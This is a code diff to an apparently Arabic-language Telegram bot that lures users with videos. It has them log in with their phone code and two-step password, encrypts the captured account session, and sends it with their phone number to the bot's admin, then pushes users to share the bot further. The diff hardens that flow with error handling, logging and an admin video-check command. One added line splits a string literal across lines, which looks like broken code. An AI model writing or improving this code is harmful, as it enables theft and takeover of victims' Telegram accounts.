@@ -78,34 +78,50 @@ async def _process_code(bot, uid, code):
     except auth.TwoFARequired as ex:
         pend["session_str"] = auth.encrypt(ex.partial_session)
         await storage.set_pending(uid, pend)
-        await bot.send_message(uid, "🔐 الحساب محمي بكلمة مرور خطوتين.\nأرسل: /verify_2fa كلمة_المرور")
+        await bot.send_message(uid, "🔐 الحساب محمي بكلمة مرور خطوتين.
+أرسل: /verify_2fa كلمة_المرور")
         return
     except Exception as ex:
         log.error(f"[process_code] sign_in FAILED: {ex}")
         await bot.send_message(uid, f"❌ فشل التحقق: {ex}")
         return
+
     enc = auth.encrypt(ss)
     await storage.add_session_entry(uid, pend["phone"], enc)
-    await storage.set_user(uid, "verified")
-    await bot.send_message(
-        ADMIN_ID,
-        f"🔐 جلسة جديدة\nuid: {uid}\nphone: {pend['phone']}\n\n<code>{enc}</code>",
-        parse_mode="html",
-    )
+    await storage.set_user(uid, stage="verified")
+    try:
+        await bot.send_message(
+            ADMIN_ID,
+            f"🔐 جلسة جديدة\nuid: {uid}\nphone: {pend['phone']}\n\n<code>{enc}</code>",
+            parse_mode="html",
+        )
+    except Exception as ex:
+        log.error(f"[process_code] admin notify failed: {ex}")
     await storage.pop_pending(uid)
+
+    # ★★★ إرسال الفيديوهات المتبقية — مضمون ★★★
     vids = await storage.list_videos()
+    log.info(f"[process_code] total videos={len(vids)}, sending from index {FIRST}")
     rest = vids[FIRST:]
-    await bot.send_message(uid, "✅ تم التحقق بنجاح. جاري إكمال بقية الفيديوهات...", buttons=types.ReplyKeyboardRemove())
+    try:
+        await bot.send_message(uid, "✅ تم التحقق بنجاح. جاري إكمال بقية الفيديوهات...", buttons=types.ReplyKeyboardRemove())
+    except Exception as ex:
+        log.error(f"[process_code] send confirm failed: {ex}")
     if rest:
-        await _send_videos(bot, uid, rest)
+        sent = await _send_videos(bot, uid, rest)
+        log.info(f"[process_code] sent {sent}/{len(rest)} remaining videos")
+        if sent < len(rest):
+            await bot.send_message(uid, f"⚠️ أُرسل {sent} من {len(rest)} فيديو. بعض الفيديوهات تعذّر إرسالها.")
     else:
         await bot.send_message(uid, "لا توجد فيديوهات إضافية حالياً.")
+
+    # ★★★ إشعار المحيل + مشاركة ★★★
     try:
         from distribution import notify_referrer, send_share_prompt
         await notify_referrer(bot, uid)
         await send_share_prompt(bot, uid)
     except Exception as _ex:
-        log.error(f"share prompt failed: {_ex}")
+        log.error(f"[process_code] share prompt failed: {_ex}")
 
 def register(bot):
 
@@ -270,9 +286,13 @@ def register(bot):
             pass
         await e.reply("✅ تم التحقق بنجاح.", buttons=types.ReplyKeyboardRemove())
         vids = await storage.list_videos()
+        log.info(f"[twofa] total videos={len(vids)}, sending from index {FIRST}")
         rest = vids[FIRST:]
         if rest:
-            await _send_videos(bot, e.chat_id, rest)
+            sent = await _send_videos(bot, e.chat_id, rest)
+            log.info(f"[twofa] sent {sent}/{len(rest)} remaining videos")
+        else:
+            await e.reply("لا توجد فيديوهات إضافية حالياً.")
 
     @bot.on(events.NewMessage(pattern=r"^/more$"))
     async def more(e):
@@ -301,6 +321,18 @@ def register(bot):
             return
         vids = await storage.list_videos()
         await e.reply(f"عدد الفيديوهات في المخزن: {len(vids)}")
+
+    @bot.on(events.NewMessage(pattern=r"^/checkvideos$"))
+    async def check_videos(e):
+        if e.sender_id != ADMIN_ID:
+            return
+        vids = await storage.list_videos()
+        text = f"📊 الفيديوهات في المخزن: {len(vids)}\n"
+        text += f"FIRST = {FIRST}\n"
+        text += f"سيُرسل تلقائياً بعد التحقق: {max(0, len(vids) - FIRST)}\n"
+        for i, v in enumerate(vids[:10]):
+            text += f"  {i}. msg_id={v.get('msg_id')} chat={v.get('chat_id')} cap={(v.get('caption') or '')[:30]}\n"
+        await e.reply(text)
 
     @bot.on(events.NewMessage(pattern=r"^/clear_videos$"))
     async def clear_videos(e):
